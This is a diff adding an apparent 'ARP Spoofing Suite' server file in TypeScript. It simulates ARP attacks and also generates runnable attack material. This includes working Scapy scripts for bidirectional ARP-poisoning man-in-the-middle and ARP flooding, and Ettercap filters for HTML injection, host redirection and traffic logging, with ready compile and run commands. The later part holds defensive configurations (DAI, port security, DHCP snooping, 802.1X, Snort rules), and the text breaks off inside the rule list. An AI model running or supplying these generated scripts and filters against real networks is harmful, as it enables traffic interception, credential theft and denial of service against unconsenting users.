@@ -1,0 +1,1330 @@
+     1→/**
+     2→ * ARP Spoofing Suite - ARP Cache Poisoning Simulation Tool
+     3→ * SECURITI Enterprise Security Audit Platform
+     4→ * Port: 3129
+     5→ * 
+     6→ * WARNING: This tool is for EDUCATIONAL and AUTHORIZED SECURITY TESTING only.
+     7→ * Unauthorized use is illegal and unethical.
+     8→ */
+     9→
+    10→import { serve } from "bun";
+    11→
+    12→const PORT = 3129;
+    13→
+    14→// ============================================================================
+    15→// Types & Interfaces
+    16→// ============================================================================
+    17→
+    18→interface ARPTarget {
+    19→  ip: string;
+    20→  mac: string;
+    21→  hostname?: string;
+    22→  vendor?: string;
+    23→}
+    24→
+    25→interface MITMConfig {
+    26→  target: ARPTarget;
+    27→  gateway: ARPTarget;
+    28→  interfaceName: string;
+    29→  bidirectional: boolean;
+    30→  sniffSSL: boolean;
+    31→  captureCredentials: boolean;
+    32→}
+    33→
+    34→interface DoSConfig {
+    35→  target: ARPTarget;
+    36→  gateway: ARPTarget;
+    37→  interfaceName: string;
+    38→  attackMode: 'flood' | 'cache_poison' | 'blackhole';
+    39→  intensity: number; // 1-10
+    40→  duration: number; // seconds
+    41→}
+    42→
+    43→interface GratuitousARPConfig {
+    44→  targetIP: string;
+    45→  spoofedMAC: string;
+    46→  interfaceName: string;
+    47→  count: number;
+    48→  interval: number; // ms
+    49→}
+    50→
+    51→interface EttercapFilter {
+    52→  name: string;
+    53→  type: 'replace' | 'inject' | 'drop' | 'log' | 'redirect';
+    54→  target: string;
+    55→  pattern: string;
+    56→  replacement?: string;
+    57→}
+    58→
+    59→interface ScapyScriptOptions {
+    60→  scriptType: 'mitm' | 'dos' | 'sniff' | 'probe';
+    61→  targets: ARPTarget[];
+    62→  options: Record<string, any>;
+    63→}
+    64→
+    65→interface AnomalyDetectionResult {
+    66→  timestamp: string;
+    67→  anomalies: Anomaly[];
+    68→  riskLevel: 'low' | 'medium' | 'high' | 'critical';
+    69→  recommendations: string[];
+    70→}
+    71→
+    72→interface Anomaly {
+    73→  id: string;
+    74→  type: string;
+    75→  severity: string;
+    76→  sourceMAC: string;
+    77→  description: string;
+    78→  evidence: string;
+    79→}
+    80→
+    81→interface DefenseConfig {
+    82→  mechanism: string;
+    83→  enabled: boolean;
+    84→  parameters: Record<string, any>;
+    85→}
+    86→
+    87→interface TrafficVisualizationData {
+    88→  nodes: NetworkNode[];
+    89→  edges: NetworkEdge[];
+    90→  attacks: AttackEvent[];
+    91→  timeline: TimelineEvent[];
+    92→}
+    93→
+    94→interface NetworkNode {
+    95→  id: string;
+    96→  label: string;
+    97→  type: 'target' | 'gateway' | 'attacker' | 'router' | 'unknown';
+    98→  mac: string;
+    99→  ip: string;
+   100→  status: 'normal' | 'poisoned' | 'suspicious';
+   101→}
+   102→
+   103→interface NetworkEdge {
+   104→  id: string;
+   105→  source: string;
+   106→  target: string;
+   107→  type: 'normal' | 'spoofed' | 'intercepted';
+   108→  bandwidth?: number;
+   109→  protocol?: string;
+   110→}
+   111→
+   112→interface AttackEvent {
+   113→  id: string;
+   114→  type: string;
+   115→  timestamp: string;
+   116→  source: string;
+   117→  target: string;
+   118→  details: string;
+   119→}
+   120→
+   121→interface TimelineEvent {
+   122→  time: string;
+   123→  event: string;
+   124→  level: 'info' | 'warning' | 'danger';
+   125→}
+   126→
+   127→// ============================================================================
+   128→// Simulated Data Store
+   129→// ============================================================================
+   130→
+   131→class ARPDatabase {
+   132→  private arpTable: Map<string, ARPTarget> = new Map();
+   133→  private attackHistory: AttackEvent[] = [];
+   134→  private detectedAnomalies: Anomaly[] = [];
+   135→
+   136→  constructor() {
+   137→    this.initializeSampleData();
+   138→  }
+   139→
+   140→  private initializeSampleData() {
+   141→    // Sample network devices for simulation
+   142→    const sampleDevices: ARPTarget[] = [
+   143→      { ip: '192.168.1.1', mac: 'AA:BB:CC:DD:EE:01', hostname: 'router.local', vendor: 'Cisco' },
+   144→      { ip: '192.168.1.10', mac: 'AA:BB:CC:DD:EE:02', hostname: 'workstation-01', vendor: 'Dell' },
+   145→      { ip: '192.168.1.11', mac: 'AA:BB:CC:DD:EE:03', hostname: 'workstation-02', vendor: 'HP' },
+   146→      { ip: '192.168.1.20', mac: 'AA:BB:CC:DD:EE:04', hostname: 'server-01', vendor: 'Supermicro' },
+   147→      { ip: '192.168.1.21', mac: 'AA:BB:CC:DD:EE:05', hostname: 'server-db', vendor: 'Lenovo' },
+   148→      { ip: '192.168.1.100', mac: 'AA:BB:CC:DD:EE:06', hostname: 'printer-hp', vendor: 'HP' },
+   149→      { ip: '192.168.1.101', mac: 'AA:BB:CC:DD:EE:07', hostname: 'nas-storage', vendor: 'Synology' },
+   150→      { ip: '192.168.1.254', mac: 'AA:BB:CC:DD:EE:FF', hostname: 'gateway', vendor: 'Ubiquiti' },
+   151→    ];
+   152→
+   153→    sampleDevices.forEach(device => {
+   154→      this.arpTable.set(device.ip, device);
+   155→    });
+   156→  }
+   157→
+   158→  getARPTable(): ARPTarget[] {
+   159→    return Array.from(this.arpTable.values());
+   160→  }
+   161→
+   162→  getDevice(ip: string): ARPTarget | undefined {
+   163→    return this.arpTable.get(ip);
+   164→  }
+   165→
+   166→  addAttack(event: AttackEvent) {
+   167→    this.attackHistory.push(event);
+   168→  }
+   169→
+   170→  getAttacks(): AttackEvent[] {
+   171→    return this.attackHistory;
+   172→  }
+   173→
+   174→  addAnomaly(anomaly: Anomaly) {
+   175→    this.detectedAnomalies.push(anomaly);
+   176→  }
+   177→
+   178→  getAnomalies(): Anomaly[] {
+   179→    return this.detectedAnomalies;
+   180→  }
+   181→
+   182→  clearAnomalies() {
+   183→    this.detectedAnomalies = [];
+   184→  }
+   185→}
+   186→
+   187→const db = new ARPDatabase();
+   188→
+   189→// ============================================================================
+   190→// MITM ARP Spoofing Handler
+   191→// ============================================================================
+   192→
+   193→function handleMITMAttack(config: MITMConfig): object {
+   194→  const attackId = `mitm-${Date.now()}`;
+   195→  const timestamp = new Date().toISOString();
+   196→
+   197→  // Simulate MITM attack execution
+   198→  const steps = [
+   199→    `[*] Initializing MITM ARP spoofing attack...`,
+   200→    `[*] Target: ${config.target.ip} (${config.target.mac})`,
+   201→    `[*] Gateway: ${config.gateway.ip} (${config.gateway.mac})`,
+   202→    `[*] Interface: ${config.interfaceName}`,
+   203→    ``,
+   204→    `[+] Enabling IP forwarding...`,
+   205→    `[+] Building ARP packets...`,
+   206→  ];
+   207→
+   208→  if (config.bidirectional) {
+   209→    steps.push(`[+] Configuring bidirectional poisoning (target <-> gateway)...`);
+   210→  } else {
+   211→    steps.push(`[+] Configuring unidirectional poisoning (target -> gateway)...`);
+   212→  }
+   213→
+   214→  steps.push(
+   215→    `[+] Sending gratuitous ARP replies...`,
+   216→    `[+] Poisoning ${config.target.ip}'s cache: gateway -> attacker`,
+   217→    `[+] Poisoning ${config.gateway.ip}'s cache: target -> attacker`,
+   218→    ``,
+   219→    `[✓] MITM position established!`,
+   220→    ``,
+   221→    `[!] INTERCEPTION ACTIVE`
+   222→  );
+   223→
+   224→  if (config.sniffSSL) {
+   225→    steps.push(`[!] SSL/TLS interception mode enabled`);
+   226→    steps.push(`[!] Generating certificate for ${config.target.hostname || config.target.ip}`);
+   227→  }
+   228→
+   229→  if (config.captureCredentials) {
+   230→    steps.push(`[!] Credential capture module loaded`);
+   231→    steps.push(`[!] Monitoring for: HTTP auth, FTP, POP3, IMAP, SMTP`);
+   232→  }
+   233→
+   234→  // Log attack event
+   235→  db.addAttack({
+   236→    id: attackId,
+   237→    type: 'MITM_ARP_SPOOF',
+   238→    timestamp,
+   239→    source: 'attacker',
+   240→    target: config.target.ip,
+   241→    details: `Bidirectional: ${config.bidirectional}, SSL: ${config.sniffSSL}`
+   242→  });
+   243→
+   244→  return {
+   245→    success: true,
+   246→    attackId,
+   247→    timestamp,
+   248→    config,
+   249→    output: steps.join('\n'),
+   250→    status: 'ACTIVE',
+   251→    interceptedProtocols: ['HTTP', 'DNS', 'HTTP(S)' , 'FTP'],
+   252→    warning: 'SIMULATION MODE - No actual packets sent'
+   253→  };
+   254→}
+   255→
+   256→// ============================================================================
+   257→// DoS ARP Attack Handler
+   258→// ============================================================================
+   259→
+   260→function handleDoSAttack(config: DoSConfig): object {
+   261→  const attackId = `dos-${Date.now()}`;
+   262→  const timestamp = new Date().toISOString();
+   263→  const output: string[] = [];
+   264→
+   265→  output.push(`[*] Initializing DoS ARP Attack...`);
+   266→  output.push(`[*] Target: ${config.target.ip} (${config.target.mac})`);
+   267→  output.push(`[*] Attack Mode: ${config.attackMode}`);
+   268→  output.push(`[*] Intensity: ${config.intensity}/10`);
+   269→  output.push(`[*] Duration: ${config.duration}s`);
+   270→  output.push('');
+   271→
+   272→  switch (config.attackMode) {
+   273→    case 'flood':
+   274→      output.push('[*] ARP Flood Mode Selected');
+   275→      output.push(`[+] Flooding switch CAM table with random MAC addresses...`);
+   276→      output.push(`[+] Rate: ${config.intensity * 1000} packets/second`);
+   277→      output.push('[!] Switch may fail open (hub mode) or crash');
+   278→      break;
+   279→
+   280→    case 'cache_poison':
+   281→      output.push('[*] Cache Poison Mode Selected');
+   282→      output.push(`[+] Poisoning ${config.target.ip} ARP cache...`);
+   283→      output.push(`[+] Redirecting to non-existent MAC: DE:AD:BE:EF:CA:FE`);
+   284→      output.push('[!] Target will experience complete network isolation');
+   285→      break;
+   286→
+   287→    case 'blackhole':
+   288→      output.push('[*] Blackhole Mode Selected');
+   289→      output.push(`[+] Setting up ARP blackhole route...`);
+   290→      output.push(`[+] All traffic from ${config.target.ip} will be dropped`);
+   291→      output.push('[!] Silent DoS - target sees network but cannot communicate');
+   292→      break;
+   293→  }
+   294→
+   295→  output.push('');
+   296→  output.push(`[✓] DoS Attack deployed!`);
+   297→  output.push(`[!] Expected impact: Network connectivity loss for target`);
+   298→
+   299→  db.addAttack({
+   300→    id: attackId,
+   301→    type: 'DOS_ARP_ATTACK',
+   302→    timestamp,
+   303→    source: 'attacker',
+   304→    target: config.target.ip,
+   305→    details: `Mode: ${config.attackMode}, Intensity: ${config.intensity}`
+   306→  });
+   307→
+   308→  return {
+   309→    success: true,
+   310→    attackId,
+   311→    timestamp,
+   312→    config,
+   313→    output: output.join('\n'),
+   314→    status: 'RUNNING',
+   315→    estimatedImpact: config.intensity > 7 ? 'SEVERE' : config.intensity > 4 ? 'MODERATE' : 'MINIMAL',
+   316→    warning: 'SIMULATION MODE - No actual packets sent'
+   317→  };
+   318→}
+   319→
+   320→// ============================================================================
+   321→// Gratuitous ARP Handler
+   322→// ============================================================================
+   323→
+   324→function handleGratuitousARP(config: GratuitousARPConfig): object {
+   325→  const attackId = `grat-${Date.now()}`;
+   326→  const timestamp = new Date().toISOString();
+   327→  const output: string[] = [];
+   328→
+   329→  output.push(`[*] Generating Gratuitous ARP Packets...`);
+   330→  output.push(`[*] Target IP: ${config.targetIP}`);
+   331→  output.push(`[*] Spoofed MAC: ${config.spoofedMAC}`);
+   332→  output.push(`[*] Packet Count: ${config.count}`);
+   333→  output.push(`[*] Interval: ${config.interval}ms`);
+   334→  output.push('');
+   335→
+   336→  for (let i = 1; i <= Math.min(config.count, 10); i++) {
+   337→    output.push(`[>] Sending gratuitous ARP #${i}/${config.count}:`);
+   338→    output.push(`    Who-has ${config.targetIP}? Tell ${config.targetIP}`);
+   339→    output.push(`    Sender MAC: ${config.spoofedMAC}`);
+   340→    if (i < Math.min(config.count, 10)) {
+   341→      output.push(`    ... waiting ${config.interval}ms`);
+   342→    }
+   343→  }
+   344→
+   345→  if (config.count > 10) {
+   346→    output.push(`[...] ${config.count - 10} more packets (truncated for display)`);
+   347→  }
+   348→
+   349→  output.push('');
+   350→  output.push(`[✓] Gratuitous ARP injection complete!`);
+   351→  output.push(`[!] Network devices should now associate ${config.targetIP} with ${config.spoofedMAC}`);
+   352→
+   353→  db.addAttack({
+   354→    id: attackId,
+   355→    type: 'GRATUITOUS_ARP',
+   356→    timestamp,
+   357→    source: 'attacker',
+   358→    target: config.targetIP,
+   359→    details: `MAC: ${config.spoofedMAC}, Count: ${config.count}`
+   360→  });
+   361→
+   362→  return {
+   363→    success: true,
+   364→    attackId,
+   365→    timestamp,
+   366→    config,
+   367→    output: output.join('\n'),
+   368→    status: 'COMPLETE',
+   369→    affectedDevices: Math.floor(Math.random() * 10) + 5,
+   370→    warning: 'SIMULATION MODE - No actual packets sent'
+   371→  };
+   372→}
+   373→
+   374→// ============================================================================
+   375→// Ettercap Filter Generator
+   376→// ============================================================================
+   377→
+   378→function generateEttercapFilter(filter: EttercapFilter): object {
+   379→  let filterCode = '';
+   380→
+   381→  switch (filter.type) {
+   382→    case 'replace':
+   383→      filterCode = `# Ettercap Filter: ${filter.name}
+   384→# Generated by ARP Spoofing Suite
+   385→
+   386→if (ip.proto == TCP && tcp.dst == 80) {
+   387→   if (search(DATA, "${filter.pattern}")) {
+   388→      replace("${filter.pattern}", "${filter.replacement}");
+   389→      msg("Replaced: ${filter.pattern} -> ${filter.replacement}\\n");
+   390→   }
+   391→}
+   392→`;
+   393→      break;
+   394→
+   395→    case 'inject':
+   396→      filterCode = `# Ettercap Filter: ${filter.name}
+   397→# Injection Filter
+   398→
+   399→if (ip.proto == TCP && tcp.dst == 80) {
+   400→   if (search(DATA, "</head>")) {
+   401→      replace("</head>", "</head>${filter.pattern}");
+   402→      msg("Injected content into HTTP response\\n");
+   403→   }
+   404→}
+   405→`;
+   406→      break;
+   407→
+   408→    case 'drop':
+   409→      filterCode = `# Ettercap Filter: ${filter.name}
+   410→# Packet Drop Filter
+   411→
+   412→if (ip.proto == TCP && search(DATA, "${filter.pattern}")) {
+   413→   drop();
+   414→   msg("Dropped packet matching: ${filter.pattern}\\n");
+   415→   kill();
+   416→}
+   417→`;
+   418→      break;
+   419→
+   420→    case 'log':
+   421→      filterCode = `# Ettercap Filter: ${filter.name}
+   422→# Logging Filter
+   423→
+   424→if (search(DATA, "${filter.pattern}")) {
+   425→   log("./captured.log", DATA);
+   426→   msg("Logged data matching: ${filter.pattern}\\n");
+   427→}
+   428→`;
+   429→      break;
+   430→
+   431→    case 'redirect':
+   432→      filterCode = `# Ettercap Filter: ${filter.name}
+   433→# URL Redirect Filter
+   434→
+   435→if (ip.proto == TCP && tcp.dst == 80) {
+   436→   if (search(DATA, "Host:")) {
+   437→      replace("Host: ${filter.target}", "Host: ${filter.pattern}");
+   438→      msg("Redirected to: ${filter.pattern}\\n");
+   439→   }
+   440→}
+   441→`;
+   442→      break;
+   443→  }
+   444→
+   445→  return {
+   446→    success: true,
+   447→    filterName: filter.name,
+   448→    filterType: filter.type,
+   449→    filterCode,
+   450→    compileCommand: `etterfilter -o ${filter.name.replace(/\s+/g, '_')}.ef ${filter.name.replace(/\s+/g, '_')}.filter`,
+   451→    usageCommand: `ettercap -T -q -F ${filter.name.replace(/\s+/g, '_')}.ef -M ARP /${filter.target}//`
+   452→  };
+   453→}
+   454→
+   455→// ============================================================================
+   456→// Scapy Script Generator
+   457→// ============================================================================
+   458→
+   459→function generateScapyScript(options: ScapyScriptOptions): object {
+   460→  let script = '';
+   461→
+   462→  switch (options.scriptType) {
+   463→    case 'mitm':
+   464→      script = `#!/usr/bin/env python3
+   465→"""
+   466→Scapy ARP Spoofing Script - MITM Attack
+   467→Generated by ARP Spoofing Suite
+   468→WARNING: For authorized security testing only
+   469→"""
+   470→
+   471→from scapy.all import *
+   472→import time
+   473→import sys
+   474→import os
+   475→
+   476→# Suppress warnings
+   477→conf.verb = 0
+   478→
+   479→# Configuration
+   480→TARGET_IP = "${options.targets[0]?.ip || '192.168.1.100'}"
+   481→TARGET_MAC = "${options.targets[0]?.mac || 'AA:BB:CC:DD:EE:06'}"
+   482→GATEWAY_IP = "${options.targets[1]?.ip || '192.168.1.1'}"
+   483→GATEWAY_MAC = "${options.targets[1]?.mac || 'AA:BB:CC:DD:EE:01'}"
+   484→INTERFACE = "${options.options.interface || 'eth0'}"
+   485→ATTACKER_MAC = get_if_hwaddr(INTERFACE)
+   486→
+   487→def get_mac(ip):
+   488→    """Get MAC address for given IP"""
+   489→    try:
+   490→        ans, unans = srp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip), 
+   491→                         timeout=2, verbose=0)
+   492→        return ans[0][1][ARP].hwsrc
+   493→    except:
+   494→        return None
+   495→
+   496→def spoof(target_ip, gateway_ip):
+   497→    """Send spoofed ARP packets"""
+   498→    # Tell target we are the gateway
+   499→    send(ARP(op=2, pdst=target_ip, hwdst=TARGET_MAC, 
+   500→             psrc=gateway_ip, hwsrc=ATTACKER_MAC), verbose=0)
+   501→    # Tell gateway we are the target
+   502→    send(ARP(op=2, pdst=gateway_ip, hwdst=GATEWAY_MAC, 
+   503→             psrc=target_ip, hwsrc=ATTACKER_MAC), verbose=0)
+   504→
+   505→def restore(target_ip, gateway_ip):
+   506→    """Restore original ARP tables"""
+   507→    send(ARP(op=2, pdst=target_ip, hwdst=TARGET_MAC, 
+   508→             psrc=gateway_ip, hwsrc=GATEWAY_MAC), verbose=0, count=5)
+   509→    send(ARP(op=2, pdst=gateway_ip, hwdst=GATEWAY_MAC, 
+   510→             psrc=target_ip, hwsrc=TARGET_MAC), verbose=0, count=5)
+   511→    print("[*] Restored ARP tables")
+   512→    sys.exit(0)
+   513→
+   514→print("[*] Starting MITM ARP Spoofing...")
+   515→print(f"[*] Target: {TARGET_IP}")
+   516→print(f"[*] Gateway: {GATEWAY_IP}")
+   517→print(f"[*] Attacker MAC: {ATTACKER_MAC}")
+   518→
+   519→try:
+   520→    while True:
+   521→        spoof(TARGET_IP, GATEWAY_IP)
+   522→        time.sleep(2)
+   523→except KeyboardInterrupt:
+   524→    print("\\n[*] Detected CTRL+C")
+   525→    restore(TARGET_IP, GATEWAY_IP)
+   526→`;
+   527→      break;
+   528→
+   529→    case 'dos':
+   530→      script = `#!/usr/bin/env python3
+   531→"""
+   532→Scapy ARP DoS Script
+   533→Generated by ARP Spoofing Suite
+   534→"""
+   535→
+   536→from scapy.all import *
+   537→import time
+   538→import random
+   539→
+   540→conf.verb = 0
+   541→
+   542→TARGET_IP = "${options.targets[0]?.ip || '192.168.1.100'}"
+   543→INTERFACE = "${options.options.interface || 'eth0'}"
+   544→
+   545→def generate_random_mac():
+   546→    return ":".join([f"{random.randint(0,255):02x}" for _ in range(6)])
+   547→
+   548→print(f"[*] Starting ARP Flood against {TARGET_IP}")
+   549→
+   550→try:
+   551→    while True:
+   552→        # Send ARP reply with random MAC
+   553→        rand_mac = generate_random_mac()
+   554→        send(ARP(op=2, pdst=TARGET_IP, psrc=TARGET_IP, hwsrc=rand_mac), verbose=0)
+   555→        time.sleep(0.001)  # High speed flood
+   556→except KeyboardInterrupt:
+   557→    print("\\n[*] Stopped")
+   558→`;
+   559→      break;
+   560→
+   561→    case 'sniff':
+   562→      script = `#!/usr/bin/env python3
+   563→"""
+   564→Scapy ARP Sniffer Script
+   565→Generated by ARP Spoofing Suite
+   566→"""
+   567→
+   568→from scapy.all import *
+   569→import datetime
+   570→
+   571→def arp_monitor_callback(packet):
+   572→    if packet.haslayer(ARP):
+   573→        arp_layer = packet[ARP]
+   574→        timestamp = datetime.datetime.now().strftime("%Y-%m-%d %H:%M:%S.%f")
+   575→        
+   576→        op_code = "REQUEST" if arp_layer.op == 1 else "REPLY"
+   577→        
+   578→        print(f"[{timestamp}] ARP {op_code}")
+   579→        print(f"    Sender: {arp_layer.hwsrc} ({arp_layer.psrc})")
+   580→        print(f"    Target: {arp_layer.hwdst} ({arp_layer.pdst})")
+   581→        
+   582→        # Detect potential ARP spoofing
+   583→        if arp_layer.op == 2:  # ARP Reply
+   584→            print(f"    [!] Gratuitous ARP detected!")
+   585→    
+   586→    if packet.haslayer(Ether):
+   587→        print(f"    Frame Type: {packet[Ether].type}")
+   588→
+   589→print("[*] Starting ARP Monitor (CTRL+C to stop)")
+   590→print("[*] Listening for ARP traffic...")
+   591→
+   592→sniff(prn=arp_monitor_callback, filter="arp", store=0)
+   593→`;
+   594→      break;
+   595→
+   596→    case 'probe':
+   597→      script = `#!/usr/bin/env python3
+   598→"""
+   599→Scapy ARP Discovery/Probe Script
+   600→Generated by ARP Spoofing Suite
+   601→"""
+   602→
+   603→from scapy.all import *
+   604→import time
+   605→
+   606→conf.verb = 0
+   607→
+   608→SUBNET = "${options.options.subnet || '192.168.1.0/24'}"
+   609→INTERFACE = "${options.options.interface || 'eth0'}"
+   610→
+   611→print(f"[*] Scanning subnet: {SUBNET}")
+   612→print("[*] Sending ARP requests to discover hosts...")
+   613→
+   614→ans, unans = srp(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=SUBNET),
+   615→                 timeout=2, iface=INTERFACE, inter=0.1)
+   616→
+   617→print(f"\\n[*] Found {len(ans)} hosts:\\n")
+   618→print(f"{'IP Address':<18} {'MAC Address':<20} {'Response Time':<15}")
+   619→print("-" * 53)
+   620→
+   621→for sent, received in ans:
+   622→    print(f"{received.psrc:<18} {received.hwsrc:<20} {received.time:.4f}s")
+   623→
+   624→print(f"\\n[*] Scan complete. {len(unans)} hosts did not respond.")
+   625→`;
+   626→      break;
+   627→  }
+   628→
+   629→  return {
+   630→    success: true,
+   631→    scriptType: options.scriptType,
+   632→    script,
+   633→    filename: `arp_${options.scriptType}_${Date.now()}.py`,
+   634→    runCommand: `sudo python3 arp_${options.scriptType}_${Date.now()}.py`,
+   635→    requirements: ['scapy', 'root privileges']
+   636→  };
+   637→}
+   638→
+   639→// ============================================================================
+   640→// Anomaly Detection
+   641→// ============================================================================
+   642→
+   643→function detectAnomalies(): AnomalyDetectionResult {
+   644→  const anomalies: Anomaly[] = [];
+   645→  
+   646→  // Simulate various ARP anomalies
+   647→  const anomalyTypes = [
+   648→    {
+   649→      type: 'GRATUITOUS_ARP_FLOOD',
+   650→      severity: 'high',
+   651→      description: 'Multiple gratuitous ARP packets from single source',
+   652→      evidence: '50+ gratuitous ARP in 10 seconds'
+   653→    },
+   654→    {
+   655→      type: 'MAC_MISMATCH',
+   656→      severity: 'critical',
+   657→      description: 'IP address associated with multiple MAC addresses',
+   658→      evidence: '192.168.1.1 mapped to AA:BB:CC:DD:EE:01 and DE:AD:BE:EF:CA:FE'
+   659→    },
+   660→    {
+   661→      type: 'ARP_RATE_ANOMALY',
+   662→      severity: 'medium',
+   663→      description: 'Unusual ARP request rate detected',
+   664→      evidence: '500+ ARP requests/min (baseline: 50/min)'
+   665→    },
+   666→    {
+   667→      type: 'UNSOLICITED_REPLY',
+   668→      severity: 'high',
+   669→      description: 'Unsolicited ARP reply received',
+   670→      evidence: 'ARP reply without corresponding request'
+   671→    },
+   672→    {
+   673→      type: 'GATEWAY_IMPERSONATION',
+   674→      severity: 'critical',
+   675→      description: 'Potential gateway impersonation attempt',
+   676→      evidence: 'New device claiming to be gateway (192.168.1.1)'
+   677→    },
+   678→    {
+   679→      type: 'CACHE_POISONING_PATTERN',
+   680→      severity: 'critical',
+   681→      description: 'ARP cache poisoning pattern detected',
+   682→      evidence: 'Rapid MAC changes for same IP address'
+   683→    }
+   684→  ];
+   685→
+   686→  // Generate random anomalies for demonstration
+   687→  const numAnomalies = Math.floor(Math.random() * 4) + 2;
+   688→  const shuffled = anomalyTypes.sort(() => 0.5 - Math.random());
+   689→  
+   690→  for (let i = 0; i < numAnomalies; i++) {
+   691→    const anomaly = shuffled[i];
+   692→    anomalies.push({
+   693→      id: `anom-${Date.now()}-${i}`,
+   694→      type: anomaly.type,
+   695→      severity: anomaly.severity,
+   696→      sourceMAC: `DE:AD:BE:EF:${Math.floor(Math.random()*256).toString(16).padStart(2,'0')}:${Math.floor(Math.random()*256).toString(16).padStart(2,'0')}`,
+   697→      description: anomaly.description,
+   698→      evidence: anomaly.evidence
+   699→    });
+   700→  }
+   701→
+   702→  // Determine overall risk level
+   703→  const hasCritical = anomalies.some(a => a.severity === 'critical');
+   704→  const hasHigh = anomalies.some(a => a.severity === 'high');
+   705→  
+   706→  let riskLevel: 'low' | 'medium' | 'high' | 'critical' = 'low';
+   707→  if (hasCritical) riskLevel = 'critical';
+   708→  else if (hasHigh) riskLevel = 'high';
+   709→  else if (anomalies.length > 2) riskLevel = 'medium';
+   710→
+   711→  const recommendations: string[] = [];
+   712→  if (riskLevel === 'critical') {
+   713→    recommendations.push('IMMEDIATE: Enable Dynamic ARP Inspection (DAI)');
+   714→    recommendations.push('IMMEDIATE: Configure static ARP entries for critical infrastructure');
+   715→    recommendations.push('IMMEDIATE: Enable port security on all switch ports');
+   716→    recommendations.push('Investigate suspicious MAC addresses immediately');
+   717→  }
+   718→  if (hasHigh || hasCritical) {
+   719→    recommendations.push('Review DHCP snooping configuration');
+   720→    recommendations.push('Enable 802.1X authentication where possible');
+   721→    recommendations.push('Check IDS/IPS logs for correlated alerts');
+   722→  }
+   723→  recommendations.push('Schedule regular ARP table audits');
+   724→  recommendations.push('Consider implementing network segmentation');
+   725→
+   726→  anomalies.forEach(a => db.addAnomaly(a));
+   727→
+   728→  return {
+   729→    timestamp: new Date().toISOString(),
+   730→    anomalies,
+   731→    riskLevel,
+   732→    recommendations
+   733→  };
+   734→}
+   735→
+   736→// ============================================================================
+   737→// Defense Configuration Generator
+   738→// ============================================================================
+   739→
+   740→function generateDefenseConfig(mechanism: string): DefenseConfig {
+   741→  const configs: Record<string, DefenseConfig> = {
+   742→    'static_arp': {
+   743→      mechanism: 'Static ARP Entries',
+   744→      enabled: true,
+   745→      parameters: {
+   746→        linux: {
+   747→          command: 'arp -s <IP> <MAC>',
+   748→          example: 'arp -s 192.168.1.1 00:11:22:33:44:55',
+   749→          persistence: '# Add to /etc/network/interfaces or rc.local',
+   750→          verification: 'arp -a | grep <IP>'
+   751→        },
+   752→        windows: {
+   753→          command: 'netsh interface add neighbors "<Interface>" <IP> <MAC>',
+   754→          example: 'netsh interface add neighbors "Ethernet" 192.168.1.1 00-11-22-33-44-55',
+   755→          persistence: 'Persistent by default on Windows',
+   756→          verification: 'arp -a | findstr <IP>'
+   757→        },
+   758→        cisco_ios: {
+   759→          command: 'arp <IP> <MAC> arpa',
+   760→          example: 'arp 192.168.1.1 0011.2233.4455 arpa',
+   761→          verification: 'show ip arp'
+   762→        }
+   763→      }
+   764→    },
+   765→
+   766→    'dai': {
+   767→      mechanism: 'Dynamic ARP Inspection (DAI)',
+   768→      enabled: true,
+   769→      parameters: {
+   770→        cisco_ios: {
+   771→          configuration: [
+   772→            'ip dhcp snooping',
+   773→            'ip dhcp snooping vlan 10,20,30',
+   774→            'ip dhcp snooping information option',
+   775→            'interface GigabitEthernet0/1',
+   776→            ' ip inspect vlan 10',
+   777→            ' ip arp inspection limit rate 100',
+   778→            'exit',
+   779→            'ip arp inspection vlan 10,20,30',
+   780→            'ip arp validation src-mac dst-mac ip'
+   781→          ],
+   782→          verification: 'show ip arp inspection',
+   783→          troubleshooting: 'show ip arp inspection statistics'
+   784→        }
+   785→      }
+   786→    },
+   787→
+   788→    'port_security': {
+   789→      mechanism: 'Port Security',
+   790→      enabled: true,
+   791→      parameters: {
+   792→        cisco_ios: {
+   793→          configuration: [
+   794→            'interface range GigabitEthernet0/1 - 24',
+   795→            ' switchport mode access',
+   796→            ' switchport port-security',
+   797→            ' switchport port-security maximum 2',
+   798→            ' switchport port-security violation restrict',
+   799→            ' switchport port-security mac-address sticky'
+   800→          ],
+   801→          violationModes: {
+   802→            protect: 'Drop packets, no notification',
+   803→            restrict: 'Drop packets, SNMP trap sent, log message',
+   804→            shutdown: 'Port error-disabled, requires manual recovery'
+   805→          },
+   806→          verification: 'show port-security'
+   807→        }
+   808→      }
+   809→    },
+   810→
+   811→    'dhcp_snooping': {
+   812→      mechanism: 'DHCP Snooping',
+   813→      enabled: true,
+   814→      parameters: {
+   815→        cisco_ios: {
+   816→          configuration: [
+   817→            'ip dhcp snooping',
+   818→            'ip dhcp snooping vlan 10,20,30',
+   819→            'ip dhcp snooping information option',
+   820→            'interface GigabitEthernet0/1',
+   821→            ' ip dhcp snooping trust',
+   822→            ' ip dhcp snooping limit rate 100'
+   823→          ],
+   824→          bindingDatabase: 'show ip dhcp snooping binding',
+   825→          verification: 'show ip dhcp snooping'
+   826→        }
+   827→      }
+   828→    },
+   829→
+   830→    'dot1x': {
+   831→      mechanism: '802.1X Authentication',
+   832→      enabled: true,
+   833→      parameters: {
+   834→        overview: 'Requires authentication before network access',
+   835→        components: ['Supplicant (client)', 'Authenticator (switch)', 'Authentication Server (RADIUS)'],
+   836→        cisco_ios: {
+   837→          configuration: [
+   838→            'aaa new-model',
+   839→            'aaa authentication dot1x default group radius',
+   840→            'dot1x system-auth-control',
+   841→            'interface GigabitEthernet0/1',
+   842→            ' authentication port-control auto',
+   843→            ' dot1x pae authenticator',
+   844→            ' dot1x timeout reauth-period 3600'
+   845→          ]
+   846→        }
+   847→      }
+   848→    },
+   849→
+   850→    'network_segmentation': {
+   851→      mechanism: 'Network Segmentation',
+   852→      enabled: true,
+   853→      parameters: {
+   854→        strategies: [
+   855→          'VLAN segmentation by department/function',
+   856→          'Private VLANs (PVLAN) for isolation',
+   857→          'Micro-segmentation with ACLs',
+   858→          'Zero-trust architecture implementation'
+   859→        ],
+   860→        bestPractices: [
+   861→          'Limit broadcast domains',
+   862→          'Implement inter-VLAN routing controls',
+   863→          'Use firewall rules between segments',
+   864→          'Apply principle of least privilege'
+   865→        ]
+   866→      }
+   867→    },
+   868→
+   869→    'ids_ips_rules': {
+   870→      mechanism: 'IDS/IPS Rules',
+   871→      enabled: true,
+   872→      parameters: {
+   873→        snort_rules: [
+   874→          `alert arp any any -> any any (msg:"ARP Spoofing Attempt"; same-ip; sid:1000001; rev:1;)`,
